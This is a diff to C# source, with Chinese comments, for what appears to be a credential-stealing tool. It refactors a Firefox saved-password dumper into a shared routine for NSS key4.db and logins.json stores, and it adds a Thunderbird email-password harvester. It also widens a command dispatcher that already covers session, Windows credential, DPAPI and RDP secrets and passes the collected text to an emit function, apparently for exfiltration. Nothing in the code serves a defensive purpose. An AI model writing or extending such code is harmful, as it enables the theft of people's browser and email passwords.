@@ -714,15 +714,28 @@ namespace Yj
         /// </summary>
         static string FirefoxPass()
         {
-            var sb = new StringBuilder();
-            sb.Append("===== Firefox 密码 =====\n");
-
             string roaming = Environment.GetFolderPath(
                 Environment.SpecialFolder.ApplicationData);
-            string root = Path.Combine(roaming, "Mozilla", "Firefox", "Profiles");
+            return NssPass("Firefox 密码",
+                Path.Combine(roaming, "Mozilla", "Firefox", "Profiles"));
+        }
+
+        public static string ThunderbirdPass()
+        {
+            string roaming = Environment.GetFolderPath(
+                Environment.SpecialFolder.ApplicationData);
+            return NssPass("Thunderbird 邮箱密码",
+                Path.Combine(roaming, "Thunderbird", "Profiles"));
+        }
+
+        /// <summary>Firefox 与 Thunderbird 共用 NSS key4.db + logins.json 格式。</summary>
+        static string NssPass(string title, string root)
+        {
+            var sb = new StringBuilder();
+            sb.Append("===== ").Append(title).Append(" =====\n");
             if (!Directory.Exists(root))
             {
-                sb.Append("没有 ").Append(root).Append("（没装 Firefox 或没跑过）\n");
+                sb.Append("没有 ").Append(root).Append("（没安装或没跑过）\n");
                 return sb.ToString();
             }
 
@@ -1172,10 +1185,20 @@ namespace Yj
             }
             catch (Exception ex) { sb.Append("[FAIL] Firefox 异常: ").Append(ex.Message).Append("\n\n"); }
 
-            if (!doAll && what != "session" && what != "cred" && what != "dpapi"
-                && what != "rdp" && what != "firefox")
+            try
             {
-                sb.Append("[FAIL] what 只接受 all / session / cred / dpapi / rdp / firefox\n");
+                if (doAll || what == "thunderbird")
+                {
+                    sb.Append(ThunderbirdPass());
+                    sb.Append("\n");
+                }
+            }
+            catch (Exception ex) { sb.Append("[FAIL] Thunderbird 异常: ").Append(ex.Message).Append("\n\n"); }
+
+            if (!doAll && what != "session" && what != "cred" && what != "dpapi"
+                && what != "rdp" && what != "firefox" && what != "thunderbird")
+            {
+                sb.Append("[FAIL] what 只接受 all / session / cred / dpapi / rdp / firefox / thunderbird\n");
             }
 
             emit(Encoding.UTF8.GetBytes(sb.ToString()), true, 0);
